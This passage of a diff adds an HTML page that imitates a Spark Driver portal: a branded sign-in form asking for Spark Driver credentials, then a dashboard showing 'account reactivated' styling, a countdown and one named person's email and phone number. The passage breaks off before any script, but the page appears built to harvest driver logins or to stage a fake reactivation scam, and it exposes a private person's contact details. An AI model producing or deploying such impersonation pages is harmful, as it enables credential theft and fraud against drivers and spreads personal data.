@@ -1,0 +1,2153 @@
+<!DOCTYPE html>
+<html lang="en">
+
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Spark Driver — Account Reactivated</title>
+  <link
+    href="https://fonts.googleapis.com/css2?family=Sora:wght@300;400;500;600;700;800&family=JetBrains+Mono:wght@400;500;600&display=swap"
+    rel="stylesheet">
+  <style>
+    *,
+    *::before,
+    *::after {
+      margin: 0;
+      padding: 0;
+      box-sizing: border-box;
+    }
+
+    :root {
+      --blue: #2977FF;
+      --blue-dark: #1560e8;
+      --blue-light: #e8f0ff;
+      --blue-mid: #c5d8ff;
+      --blue-dim: rgba(41, 119, 255, 0.10);
+      --bg: #eef3fb;
+      --white: #ffffff;
+      --surface: #f5f8ff;
+      --border: #d6e3ff;
+      --border-mid: #b8ccf8;
+      --text: #0f1e3d;
+      --text-mid: #3a5080;
+      --muted: #7a90b8;
+      --green: #22c55e;
+      --green-light: #dcfce7;
+      --green-dark: #16a34a;
+      --amber: #f59e0b;
+    }
+
+    body {
+      font-family: 'Sora', sans-serif;
+      background: var(--bg);
+      min-height: 100vh;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      color: var(--text);
+    }
+
+    body::before {
+      content: '';
+      position: fixed;
+      inset: 0;
+      background-image: radial-gradient(circle, rgba(41, 119, 255, 0.12) 1px, transparent 1px);
+      background-size: 28px 28px;
+      pointer-events: none;
+    }
+
+    body::after {
+      content: '';
+      position: fixed;
+      inset: 0;
+      background:
+        radial-gradient(ellipse 50% 40% at 0% 0%, rgba(41, 119, 255, 0.12) 0%, transparent 60%),
+        radial-gradient(ellipse 35% 30% at 100% 100%, rgba(41, 119, 255, 0.07) 0%, transparent 60%);
+      pointer-events: none;
+    }
+
+    /* ═══ LOGIN PAGE ═══ */
+    .login-page {
+      position: fixed;
+      inset: 0;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      z-index: 100;
+      background: var(--bg);
+    }
+
+    .login-page::before {
+      content: '';
+      position: absolute;
+      inset: 0;
+      background-image: radial-gradient(circle, rgba(41, 119, 255, 0.12) 1px, transparent 1px);
+      background-size: 28px 28px;
+      pointer-events: none;
+    }
+
+    .login-page::after {
+      content: '';
+      position: absolute;
+      inset: 0;
+      background:
+        radial-gradient(ellipse 50% 40% at 0% 0%, rgba(41, 119, 255, 0.12) 0%, transparent 60%),
+        radial-gradient(ellipse 35% 30% at 100% 100%, rgba(41, 119, 255, 0.07) 0%, transparent 60%);
+      pointer-events: none;
+    }
+
+    .login-card {
+      position: relative;
+      z-index: 2;
+      width: 420px;
+      max-width: 96vw;
+      background: var(--white);
+      border: 1px solid var(--border-mid);
+      border-radius: 24px;
+      box-shadow:
+        0 2px 0 0 var(--blue-mid),
+        0 20px 60px rgba(41, 119, 255, 0.14),
+        0 4px 16px rgba(0, 0, 0, 0.06);
+      overflow: hidden;
+      animation: riseIn 0.65s cubic-bezier(0.16, 1, 0.3, 1) forwards;
+      opacity: 0;
+    }
+
+    .login-header {
+      background: var(--blue);
+      padding: 32px 36px 28px;
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      position: relative;
+      overflow: hidden;
+    }
+
+    .login-header::before {
+      content: '';
+      position: absolute;
+      top: -40px;
+      right: -40px;
+      width: 160px;
+      height: 160px;
+      border-radius: 50%;
+      background: rgba(255,255,255,0.07);
+    }
+
+    .login-header::after {
+      content: '';
+      position: absolute;
+      bottom: -30px;
+      left: -30px;
+      width: 120px;
+      height: 120px;
+      border-radius: 50%;
+      background: rgba(255,255,255,0.05);
+    }
+
+    .login-brand {
+      display: flex;
+      align-items: center;
+      gap: 13px;
+      margin-bottom: 24px;
+      position: relative;
+      z-index: 1;
+    }
+
+    .login-brand-icon {
+      width: 52px;
+      height: 52px;
+      background: rgba(255,255,255,0.2);
+      border-radius: 14px;
+      border: 1.5px solid rgba(255,255,255,0.4);
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      overflow: hidden;
+    }
+
+    .login-brand-icon img {
+      width: 32px;
+      height: 32px;
+      object-fit: contain;
+    }
+
+    .login-brand-text .lb1 {
+      font-size: 22px;
+      font-weight: 800;
+      color: #fff;
+      line-height: 1.1;
+    }
+
+    .login-brand-text .lb2 {
+      font-size: 9px;
+      font-weight: 600;
+      color: rgba(255,255,255,0.65);
+      letter-spacing: 3.5px;
+      text-transform: uppercase;
+    }
+
+    .login-title-block {
+      text-align: center;
+      position: relative;
+      z-index: 1;
+    }
+
+    .login-title {
+      font-size: 17px;
+      font-weight: 700;
+      color: #fff;
+      margin-bottom: 5px;
+    }
+
+    .login-sub {
+      font-size: 11.5px;
+      color: rgba(255,255,255,0.65);
+      font-weight: 400;
+    }
+
+    .login-body {
+      padding: 32px 36px 28px;
+    }
+
+    .field-group {
+      margin-bottom: 18px;
+    }
+
+    .field-label {
+      font-size: 11px;
+      font-weight: 700;
+      color: var(--text-mid);
+      text-transform: uppercase;
+      letter-spacing: 1.2px;
+      margin-bottom: 8px;
+      display: block;
+    }
+
+    .field-wrap {
+      position: relative;
+    }
+
+    .field-icon {
+      position: absolute;
+      left: 14px;
+      top: 50%;
+      transform: translateY(-50%);
+      color: var(--muted);
+      display: flex;
+      align-items: center;
+    }
+
+    .field-input {
+      width: 100%;
+      height: 48px;
+      padding: 0 14px 0 42px;
+      border: 1.5px solid var(--border-mid);
+      border-radius: 12px;
+      font-family: 'Sora', sans-serif;
+      font-size: 13.5px;
+      color: var(--text);
+      background: var(--surface);
+      outline: none;
+      transition: border-color 0.2s, box-shadow 0.2s, background 0.2s;
+    }
+
+    .field-input::placeholder {
+      color: var(--muted);
+      font-weight: 400;
+    }
+
+    .field-input:focus {
+      border-color: var(--blue);
+      background: var(--white);
+      box-shadow: 0 0 0 3px rgba(41, 119, 255, 0.12);
+    }
+
+    .pw-toggle {
+      position: absolute;
+      right: 14px;
+      top: 50%;
+      transform: translateY(-50%);
+      background: none;
+      border: none;
+      cursor: pointer;
+      color: var(--muted);
+      display: flex;
+      align-items: center;
+      padding: 4px;
+      border-radius: 6px;
+      transition: color 0.2s;
+    }
+
+    .pw-toggle:hover {
+      color: var(--blue);
+    }
+
+    .forgot-row {
+      display: flex;
+      justify-content: flex-end;
+      margin-top: -8px;
+      margin-bottom: 22px;
+    }
+
+    .forgot-link {
+      font-size: 11.5px;
+      color: var(--blue);
+      font-weight: 600;
+      text-decoration: none;
+      cursor: pointer;
+    }
+
+    .forgot-link:hover {
+      text-decoration: underline;
+    }
+
+    .login-btn {
+      width: 100%;
+      height: 50px;
+      background: var(--blue);
+      color: #fff;
+      border: none;
+      border-radius: 13px;
+      font-family: 'Sora', sans-serif;
+      font-size: 14px;
+      font-weight: 700;
+      cursor: pointer;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      gap: 8px;
+      transition: background 0.2s, transform 0.1s, box-shadow 0.2s;
+      box-shadow: 0 4px 18px rgba(41, 119, 255, 0.35);
+      letter-spacing: 0.3px;
+    }
+
+    .login-btn:hover {
+      background: var(--blue-dark);
+      box-shadow: 0 6px 24px rgba(41, 119, 255, 0.45);
+      transform: translateY(-1px);
+    }
+
+    .login-btn:active {
+      transform: translateY(0);
+    }
+
+    .login-btn.loading {
+      pointer-events: none;
+      opacity: 0.8;
+    }
+
+    .btn-spinner {
+      width: 18px;
+      height: 18px;
+      border: 2.5px solid rgba(255,255,255,0.4);
+      border-top-color: #fff;
+      border-radius: 50%;
+      animation: spin 0.75s linear infinite;
+      display: none;
+    }
+
+    .login-btn.loading .btn-spinner {
+      display: block;
+    }
+
+    .login-btn.loading .btn-label {
+      display: none;
+    }
+
+    .login-error {
+      background: #fef2f2;
+      border: 1px solid #fecaca;
+      border-radius: 10px;
+      padding: 10px 14px;
+      font-size: 12px;
+      color: #b91c1c;
+      font-weight: 500;
+      margin-bottom: 16px;
+      display: none;
+      align-items: center;
+      gap: 8px;
+    }
+
+    .login-error.show {
+      display: flex;
+    }
+
+    .login-footer-note {
+      text-align: center;
+      margin-top: 20px;
+      font-size: 10.5px;
+      color: var(--muted);
+    }
+
+    .login-footer-note a {
+      color: var(--blue);
+      font-weight: 600;
+      text-decoration: none;
+    }
+
+    /* ═══ DASHBOARD SHELL ═══ */
+    .shell {
+      position: relative;
+      display: flex;
+      width: 1060px;
+      max-width: 98vw;
+      min-height: 660px;
+      background: var(--white);
+      border: 1px solid var(--border-mid);
+      border-radius: 22px;
+      overflow: hidden;
+      box-shadow:
+        0 2px 0 0 var(--blue-mid),
+        0 20px 60px rgba(41, 119, 255, 0.14),
+        0 4px 16px rgba(0, 0, 0, 0.06);
+      animation: riseIn 0.65s cubic-bezier(0.16, 1, 0.3, 1) forwards;
+      opacity: 0;
+      z-index: 1;
+      display: none;
+    }
+
+    @keyframes riseIn {
+      from {
+        opacity: 0;
+        transform: translateY(28px) scale(0.97);
+      }
+      to {
+        opacity: 1;
+        transform: translateY(0) scale(1);
+      }
+    }
+
+    /* ═══ SIDEBAR ═══ */
+    .sidebar {
+      width: 280px;
+      flex-shrink: 0;
+      background: var(--blue);
+      display: flex;
+      flex-direction: column;
+    }
+
+    .brand {
+      padding: 24px 22px 20px;
+      display: flex;
+      align-items: center;
+      gap: 12px;
+      border-bottom: 1px solid rgba(255, 255, 255, 0.15);
+    }
+
+    .brand-icon {
+      width: 44px;
+      height: 44px;
+      background: rgba(255, 255, 255, 0.2);
+      border-radius: 11px;
+      border: 1.5px solid rgba(255, 255, 255, 0.35);
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      overflow: hidden;
+      flex-shrink: 0;
+    }
+
+    .brand-icon img {
+      width: 27px;
+      height: 27px;
+      object-fit: contain;
+    }
+
+    .brand-text .t1 {
+      font-size: 18px;
+      font-weight: 800;
+      color: #fff;
+      line-height: 1.1;
+    }
+
+    .brand-text .t2 {
+      font-size: 9px;
+      font-weight: 600;
+      color: rgba(255, 255, 255, 0.65);
+      letter-spacing: 3.5px;
+      text-transform: uppercase;
+    }
+
+    .profile-card {
+      padding: 26px 22px 22px;
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      border-bottom: 1px solid rgba(255, 255, 255, 0.15);
+    }
+
+    .avatar-wrap {
+      position: relative;
+      margin-bottom: 14px;
+    }
+
+    .avatar-ring {
+      width: 86px;
+      height: 86px;
+      border-radius: 50%;
+      background: conic-gradient(#22c55e 0%, rgba(34, 197, 94, 0.4) 55%, rgba(34, 197, 94, 0.1) 100%);
+      padding: 3px;
+      animation: spinRing 9s linear infinite;
+    }
+
+    @keyframes spinRing {
+      to { transform: rotate(360deg); }
+    }
+
+    .avatar-inner {
+      width: 100%;
+      height: 100%;
+      border-radius: 50%;
+      overflow: hidden;
+      background: rgba(255, 255, 255, 0.2);
+      border: 2px solid var(--blue);
+      display: flex;
+      align-items: center;
+      justify-content: center;
+    }
+
+    .avatar-inner img {
+      width: 100%;
+      height: 100%;
+      object-fit: cover;
+      border-radius: 50%;
+    }
+
+    .status-dot {
+      position: absolute;
+      bottom: 4px;
+      right: 4px;
+      width: 15px;
+      height: 15px;
+      background: #22c55e;
+      border-radius: 50%;
+      border: 2.5px solid var(--blue);
+      animation: pulseGreen 2s ease-in-out infinite;
+    }
+
+    @keyframes pulseGreen {
+      0%, 100% { box-shadow: 0 0 0 3px rgba(34, 197, 94, 0.35); }
+      50% { box-shadow: 0 0 0 7px rgba(34, 197, 94, 0.1); }
+    }
+
+    .profile-name {
+      font-size: 15px;
+      font-weight: 700;
+      color: #fff;
+      text-align: center;
+      margin-bottom: 4px;
+    }
+
+    .profile-tag {
+      font-size: 9.5px;
+      font-weight: 600;
+      color: rgba(255, 255, 255, 0.6);
+      letter-spacing: 2.5px;
+      text-transform: uppercase;
+      margin-bottom: 20px;
+    }
+
+    .info-rows {
+      width: 100%;
+      display: flex;
+      flex-direction: column;
+      gap: 9px;
+    }
+
+    .info-row {
+      display: flex;
+      align-items: flex-start;
+      gap: 10px;
+      background: rgba(255, 255, 255, 0.12);
+      border: 1px solid rgba(255, 255, 255, 0.2);
+      border-radius: 9px;
+      padding: 9px 12px;
+    }
+
+    .info-icon {
+      width: 28px;
+      height: 28px;
+      background: rgba(255, 255, 255, 0.2);
+      border-radius: 7px;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      flex-shrink: 0;
+    }
+
+    .info-icon svg {
+      color: #fff;
+    }
+
+    .info-content { flex: 1; min-width: 0; }
+
+    .info-label {
+      font-size: 9px;
+      font-weight: 700;
+      color: rgba(255, 255, 255, 0.55);
+      text-transform: uppercase;
+      letter-spacing: 1.5px;
+      margin-bottom: 3px;
+    }
+
+    .info-value {
+      font-size: 12px;
+      font-weight: 600;
+      color: #fff;
+      white-space: nowrap;
+      overflow: hidden;
+      text-overflow: ellipsis;
+      font-family: 'JetBrains Mono', monospace;
+    }
+
+    /* Sidebar nav */
+    .sidebar-nav {
+      padding: 16px 14px;
+      display: flex;
+      flex-direction: column;
+      gap: 4px;
+    }
+
+    .nav-item {
+      display: flex;
+      align-items: center;
+      gap: 10px;
+      padding: 10px 12px;
+      border-radius: 10px;
+      font-size: 12.5px;
+      font-weight: 500;
+      color: rgba(255,255,255,0.65);
+      cursor: pointer;
+      transition: background 0.15s, color 0.15s;
+    }
+
+    .nav-item:hover {
+      background: rgba(255,255,255,0.1);
+      color: #fff;
+    }
+
+    .nav-item.active {
+      background: rgba(255,255,255,0.18);
+      color: #fff;
+      font-weight: 700;
+    }
+
+    .nav-item svg {
+      flex-shrink: 0;
+    }
+
+    .sidebar-footer {
+      margin-top: auto;
+      padding: 18px 22px;
+      border-top: 1px solid rgba(255, 255, 255, 0.15);
+    }
+
+    .account-status {
+      background: rgba(34, 197, 94, 0.18);
+      border: 1px solid rgba(34, 197, 94, 0.45);
+      border-radius: 9px;
+      padding: 10px 13px;
+      display: flex;
+      align-items: center;
+      gap: 9px;
+    }
+
+    .status-icon { font-size: 16px; flex-shrink: 0; }
+
+    .status-text .s1 {
+      font-size: 11px;
+      font-weight: 700;
+      color: #bbf7d0;
+    }
+
+    .status-text .s2 {
+      font-size: 10px;
+      color: rgba(187, 247, 208, 0.65);
+      margin-top: 2px;
+    }
+
+    /* ═══ MAIN PANEL ═══ */
+    .main {
+      flex: 1;
+      display: flex;
+      flex-direction: column;
+      padding: 32px 36px 28px;
+      background: var(--white);
+      overflow-y: auto;
+    }
+
+    .topbar {
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      margin-bottom: 26px;
+    }
+
+    .breadcrumb {
+      display: flex;
+      align-items: center;
+      gap: 7px;
+      font-size: 11px;
+      color: var(--muted);
+      font-weight: 500;
+    }
+
+    .breadcrumb .sep { color: var(--blue-mid); }
+    .breadcrumb .current { color: var(--blue); font-weight: 700; }
+
+    .session-badge {
+      display: flex;
+      align-items: center;
+      gap: 6px;
+      background: var(--green-light);
+      border: 1px solid #86efac;
+      border-radius: 20px;
+      padding: 5px 13px;
+      font-size: 10px;
+      font-weight: 700;
+      color: var(--green-dark);
+      letter-spacing: 0.3px;
+    }
+
+    .session-dot {
+      width: 6px;
+      height: 6px;
+      background: var(--green);
+      border-radius: 50%;
+      animation: pulseDot 2s ease-in-out infinite;
+    }
+
+    @keyframes pulseDot {
+      0%, 100% { opacity: 1; transform: scale(1); }
+      50% { opacity: 0.4; transform: scale(0.8); }
+    }
+
+    /* ═══ SUCCESS HERO ═══ */
+    .success-hero {
+      background: linear-gradient(135deg, #f0fdf4 0%, #dcfce7 60%, #d1fae5 100%);
+      border: 1px solid #86efac;
+      border-left: 4px solid var(--green);
+      border-radius: 16px;
+      padding: 28px 28px 24px;
+      margin-bottom: 22px;
+      animation: fadeUp 0.5s 0.3s ease both;
+      opacity: 0;
+      position: relative;
+      overflow: hidden;
+    }
+
+    .success-hero::after {
+      content: '✓';
+      position: absolute;
+      right: 24px;
+      top: 50%;
+      transform: translateY(-50%);
+      font-size: 80px;
+      font-weight: 900;
+      color: rgba(34,197,94,0.1);
+      line-height: 1;
+    }
+
+    .success-header {
+      display: flex;
+      align-items: center;
+      gap: 14px;
+      margin-bottom: 14px;
+    }
+
+    .success-icon-wrap {
+      width: 52px;
+      height: 52px;
+      background: linear-gradient(135deg, #22c55e, #16a34a);
+      border-radius: 14px;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      box-shadow: 0 4px 16px rgba(34, 197, 94, 0.4);
+      flex-shrink: 0;
+      animation: successPop 0.6s 0.6s cubic-bezier(0.16, 1, 0.3, 1) both;
+    }
+
+    @keyframes successPop {
+      from { transform: scale(0.5); opacity: 0; }
+      to { transform: scale(1); opacity: 1; }
+    }
+
+    .success-icon-wrap svg {
+      color: #fff;
+    }
+
+    .success-titles .st1 {
+      font-size: 18px;
+      font-weight: 800;
+      color: #15803d;
+      line-height: 1.2;
+    }
+
+    .success-titles .st2 {
+      font-size: 10px;
+      font-weight: 600;
+      color: #16a34a;
+      letter-spacing: 2px;
+      text-transform: uppercase;
+      margin-top: 4px;
+    }
+
+    .success-body {
+      font-size: 13px;
+      color: #166534;
+      line-height: 1.75;
+      max-width: 520px;
+    }
+
+    /* ═══ COUNTDOWN SECTION ═══ */
+    .countdown-section {
+      background: var(--surface);
+      border: 1px solid var(--border-mid);
+      border-radius: 16px;
+      padding: 22px 24px;
+      margin-bottom: 20px;
+      animation: fadeUp 0.5s 0.45s ease both;
+      opacity: 0;
+    }
+
+    .countdown-header {
+      display: flex;
+      align-items: center;
+      gap: 10px;
+      margin-bottom: 18px;
+    }
+
+    .countdown-icon {
+      width: 36px;
+      height: 36px;
+      background: var(--blue-light);
+      border-radius: 9px;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      border: 1px solid var(--border-mid);
+      flex-shrink: 0;
+    }
+
+    .countdown-title {
+      font-size: 13px;
+      font-weight: 700;
+      color: var(--text);
+    }
+
+    .countdown-subtitle {
+      font-size: 10px;
+      color: var(--muted);
+      margin-top: 2px;
+    }
+
+    .timer-grid {
+      display: flex;
+      align-items: center;
+      gap: 10px;
+      justify-content: center;
+      margin-bottom: 16px;
+    }
+
+    .timer-unit {
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      gap: 5px;
+    }
+
+    .timer-box {
+      background: var(--white);
+      border: 2px solid var(--border-mid);
+      border-radius: 12px;
+      padding: 12px 18px;
+      min-width: 72px;
+      text-align: center;
+      font-family: 'JetBrains Mono', monospace;
+      font-size: 28px;
+      font-weight: 700;
+      color: var(--blue);
+      box-shadow: 0 2px 10px rgba(41, 119, 255, 0.1);
+      position: relative;
+      overflow: hidden;
+      transition: transform 0.1s;
+    }
+
+    .timer-box::before {
+      content: '';
+      position: absolute;
+      inset: 0;
+      background: linear-gradient(180deg, rgba(255,255,255,0.6) 0%, transparent 50%);
+      pointer-events: none;
+    }
+
+    .timer-sep {
+      font-size: 26px;
+      font-weight: 700;
+      color: var(--blue-mid);
+      font-family: 'JetBrains Mono', monospace;
+      margin-bottom: 20px;
+      animation: sepBlink 1s step-start infinite;
+    }
+
+    @keyframes sepBlink {
+      0%, 100% { opacity: 1; }
+      50% { opacity: 0.2; }
+    }
+
+    .timer-label {
+      font-size: 9px;
+      font-weight: 700;
+      color: var(--muted);
+      text-transform: uppercase;
+      letter-spacing: 1.5px;
+    }
+
+    .countdown-note {
+      text-align: center;
+      font-size: 11.5px;
+      color: var(--text-mid);
+      background: var(--blue-light);
+      border: 1px solid var(--border-mid);
+      border-radius: 9px;
+      padding: 9px 14px;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      gap: 7px;
+    }
+
+    .countdown-note svg {
+      flex-shrink: 0;
+      color: var(--blue);
+    }
+
+    /* ═══ PROGRESS STEPS ═══ */
+    .steps-row {
+      display: flex;
+      gap: 10px;
+      margin-bottom: 20px;
+      animation: fadeUp 0.5s 0.6s ease both;
+      opacity: 0;
+    }
+
+    .step {
+      flex: 1;
+      background: var(--surface);
+      border: 1px solid var(--border);
+      border-radius: 11px;
+      padding: 13px 14px;
+      display: flex;
+      flex-direction: column;
+      gap: 6px;
+    }
+
+    .step.done {
+      background: var(--green-light);
+      border-color: #86efac;
+    }
+
+    .step.active {
+      background: var(--blue-light);
+      border-color: var(--blue-mid);
+      box-shadow: 0 2px 12px rgba(41, 119, 255, 0.12);
+    }
+
+    .step-num {
+      font-size: 9px;
+      font-weight: 700;
+      color: var(--muted);
+      letter-spacing: 1.5px;
+      text-transform: uppercase;
+    }
+
+    .step.done .step-num { color: var(--green-dark); }
+    .step.active .step-num { color: var(--blue); }
+
+    .step-title {
+      font-size: 11.5px;
+      font-weight: 600;
+      color: var(--muted);
+    }
+
+    .step.done .step-title { color: var(--green-dark); }
+    .step.active .step-title { color: var(--text); }
+
+    .step-indicator {
+      width: 7px;
+      height: 7px;
+      border-radius: 50%;
+      background: var(--border-mid);
+    }
+
+    .step.done .step-indicator {
+      background: var(--green);
+      box-shadow: 0 0 7px rgba(34, 197, 94, 0.5);
+    }
+
+    .step.active .step-indicator {
+      background: var(--blue);
+      box-shadow: 0 0 7px rgba(41, 119, 255, 0.5);
+      animation: pulseDot 1.6s ease-in-out infinite;
+    }
+
+    /* ═══ INFO CARDS ROW ═══ */
+    .info-cards {
+      display: flex;
+      gap: 12px;
+      margin-bottom: 20px;
+      animation: fadeUp 0.5s 0.75s ease both;
+      opacity: 0;
+    }
+
+    .info-card {
+      flex: 1;
+      background: var(--surface);
+      border: 1px solid var(--border);
+      border-radius: 12px;
+      padding: 14px 16px;
+    }
+
+    .info-card-label {
+      font-size: 9.5px;
+      font-weight: 700;
+      color: var(--muted);
+      text-transform: uppercase;
+      letter-spacing: 1.5px;
+      margin-bottom: 6px;
+    }
+
+    .info-card-value {
+      font-size: 13px;
+      font-weight: 700;
+      color: var(--text);
+      display: flex;
+      align-items: center;
+      gap: 6px;
+    }
+
+    .ic-dot {
+      width: 7px;
+      height: 7px;
+      border-radius: 50%;
+      flex-shrink: 0;
+    }
+
+    .ic-dot.green { background: var(--green); }
+    .ic-dot.blue { background: var(--blue); }
+    .ic-dot.amber { background: var(--amber); }
+
+    /* ═══ PANEL FOOTER ═══ */
+    .panel-footer {
+      margin-top: auto;
+      padding-top: 20px;
+      border-top: 1px solid var(--border);
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      font-size: 10.5px;
+      color: var(--muted);
+      font-weight: 500;
+      animation: fadeUp 0.4s 0.9s ease both;
+      opacity: 0;
+    }
+
+    .panel-footer .lock {
+      display: flex;
+      align-items: center;
+      gap: 5px;
+      color: var(--blue);
+      font-weight: 600;
+    }
+
+    @keyframes scanMove {
+      0%   { top: 0%;   opacity: 0; }
+      10%  { opacity: 1; }
+      90%  { opacity: 1; }
+      100% { top: 100%; opacity: 0; }
+    }
+
+    @keyframes fadeUp {
+      from { opacity: 0; transform: translateY(12px); }
+      to { opacity: 1; transform: translateY(0); }
+    }
+
+    @keyframes spin {
+      to { transform: rotate(360deg); }
+    }
+
+    /* ═══ RESPONSIVE ═══ */
+    @media (max-width: 700px) {
+      .shell { flex-direction: column; min-height: auto; }
+      .sidebar { width: 100%; }
+      .main { padding: 20px 18px; }
+      .info-cards { flex-direction: column; }
+      .steps-row { flex-direction: column; }
+      .timer-box { min-width: 54px; font-size: 22px; padding: 9px 12px; }
+    }
+  </style>
+</head>
+
+<body>
+
+  <!-- ═══════════════════════════════════════════
+       LOGIN PAGE
+  ═══════════════════════════════════════════ -->
+  <div class="login-page" id="loginPage">
+    <div class="login-card">
+
+      <div class="login-header">
+        <div class="login-brand">
+          <div class="login-brand-icon">
+            <img
+              src="https://play-lh.googleusercontent.com/LQU1tVo5g1nshhhi5UBXj0ca5PoZD4iJeHzoU52McE0XnSiz53BnllU0cwWZ22PFLw"
+              alt="Spark" />
+          </div>
+          <div class="login-brand-text">
+            <div class="lb1">Spark</div>
+            <div class="lb2">Driver Portal</div>
+          </div>
+        </div>
+        <div class="login-title-block">
+          <div class="login-title">Sign in to your account</div>
+          <div class="login-sub">Use your Spark Driver credentials to continue</div>
+        </div>
+      </div>
+
+      <div class="login-body">
+
+        <div class="login-error" id="loginError">
+          <svg width="15" height="15" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2">
+            <circle cx="12" cy="12" r="10"/><line x1="12" y1="8" x2="12" y2="12"/>
+            <line x1="12" y1="16" x2="12.01" y2="16"/>
+          </svg>
+          <span id="loginErrorText">Invalid email or password. Please try again.</span>
+        </div>
+
+        <div class="field-group">
+          <label class="field-label" for="loginEmail">Email Address</label>
+          <div class="field-wrap">
+            <div class="field-icon">
+              <svg width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2">
+                <rect x="2" y="4" width="20" height="16" rx="2"/>
+                <path d="m2 7 10 7 10-7"/>
+              </svg>
+            </div>
+            <input class="field-input" type="email" id="loginEmail" placeholder="yourname@email.com" autocomplete="email" />
+          </div>
+        </div>
+
+        <div class="field-group">
+          <label class="field-label" for="loginPassword">Password</label>
+          <div class="field-wrap">
+            <div class="field-icon">
+              <svg width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2">
+                <rect x="3" y="11" width="18" height="11" rx="2"/>
+                <path d="M7 11V7a5 5 0 0 1 10 0v4"/>
+              </svg>
+            </div>
+            <input class="field-input" type="password" id="loginPassword" placeholder="••••••••••" autocomplete="current-password" />
+            <button class="pw-toggle" id="pwToggle" type="button" onclick="togglePw()">
+              <svg id="eyeIcon" width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2">
+                <path d="M1 12s4-8 11-8 11 8 11 8-4 8-11 8-11-8-11-8z"/>
+                <circle cx="12" cy="12" r="3"/>
+              </svg>
+            </button>
+          </div>
+        </div>
+
+        <div class="forgot-row">
+          <a class="forgot-link" href="#">Forgot password?</a>
+        </div>
+
+        <button class="login-btn" id="loginBtn" onclick="doLogin()">
+          <div class="btn-spinner"></div>
+          <span class="btn-label">Sign In</span>
+        </button>
+
+        <div class="login-footer-note">
+          Need help? <a href="#">Contact Spark Support</a>
+        </div>
+
+      </div>
+    </div>
+  </div>
+
+  <!-- ═══════════════════════════════════════════
+       DASHBOARD
+  ═══════════════════════════════════════════ -->
+  <div class="shell" id="dashShell">
+
+    <!-- ═══ SIDEBAR ═══ -->
+    <aside class="sidebar">
+
+      <div class="brand">
+        <div class="brand-icon">
+          <img
+            src="https://play-lh.googleusercontent.com/LQU1tVo5g1nshhhi5UBXj0ca5PoZD4iJeHzoU52McE0XnSiz53BnllU0cwWZ22PFLw"
+            alt="Spark" id="brandLogo" />
+        </div>
+        <div class="brand-text">
+          <div class="t1">Spark</div>
+          <div class="t2">Driver</div>
+        </div>
+      </div>
+
+      <div class="profile-card">
+        <div class="avatar-wrap">
+          <div class="avatar-ring">
+            <div class="avatar-inner">
+              <img src="redd.jpeg" alt="Profile" id="profileImg" style="width:100%;height:100%;object-fit:cover;border-radius:50%;" />
+            </div>
+          </div>
+          <div class="status-dot"></div>
+        </div>
+        <div class="profile-name" id="profileName">Abdelbasset Labiad</div>
+        <div class="profile-tag">Driver Account</div>
+
+        <div class="info-rows">
+          <div class="info-row">
+            <div class="info-icon">
+              <svg width="13" height="13" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2">
+                <path d="M20 21v-2a4 4 0 0 0-4-4H8a4 4 0 0 0-4 4v2"/>
+                <circle cx="12" cy="7" r="4"/>
+              </svg>
+            </div>
+            <div class="info-content">
+              <div class="info-label">Full Name</div>
+              <div class="info-value" id="infoName">Abdelbasset Labiad</div>
+            </div>
+          </div>
+
+          <div class="info-row">
+            <div class="info-icon">
+              <svg width="13" height="13" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2">
+                <rect x="2" y="4" width="20" height="16" rx="2"/>
+                <path d="m2 7 10 7 10-7"/>
+              </svg>
+            </div>
+            <div class="info-content">
+              <div class="info-label">Email</div>
+              <div class="info-value" id="infoEmail">abdolabiad31@gmail.com</div>
+            </div>
+          </div>
+
+          <div class="info-row">
+            <div class="info-icon">
+              <svg width="13" height="13" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2">
+                <path d="M22 16.92v3a2 2 0 0 1-2.18 2 19.79 19.79 0 0 1-8.63-3.07A19.5 19.5 0 0 1 4.69 11.9 19.79 19.79 0 0 1 1.61 3.27 2 2 0 0 1 3.59 1h3a2 2 0 0 1 2 1.72c.127.96.361 1.903.7 2.81a2 2 0 0 1-.45 2.11L7.91 8.56a16 16 0 0 0 7.53 7.53l.98-.98a2 2 0 0 1 2.11-.45c.907.339 1.85.573 2.81.7A2 2 0 0 1 22 16.92z"/>
+              </svg>
+            </div>
+            <div class="info-content">
+              <div class="info-label">Phone</div>
+              <div class="info-value" id="infoPhone">8162671103</div>
+            </div>
+          </div>
+        </div>
+      </div>
+
+      <!-- Sidebar Nav -->
+      <nav class="sidebar-nav">
+        <div class="nav-item active">
+          <svg width="15" height="15" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2">
+            <rect x="3" y="3" width="7" height="7"/><rect x="14" y="3" width="7" height="7"/>
+            <rect x="14" y="14" width="7" height="7"/><rect x="3" y="14" width="7" height="7"/>
+          </svg>
+          Dashboard
+        </div>
+        <div class="nav-item">
+          <svg width="15" height="15" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2">
+            <path d="M20 21v-2a4 4 0 0 0-4-4H8a4 4 0 0 0-4 4v2"/><circle cx="12" cy="7" r="4"/>
+          </svg>
+          Account
+        </div>
+        <div class="nav-item">
+          <svg width="15" height="15" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2">
+            <path d="M12 20h9"/><path d="M16.5 3.5a2.121 2.121 0 0 1 3 3L7 19l-4 1 1-4L16.5 3.5z"/>
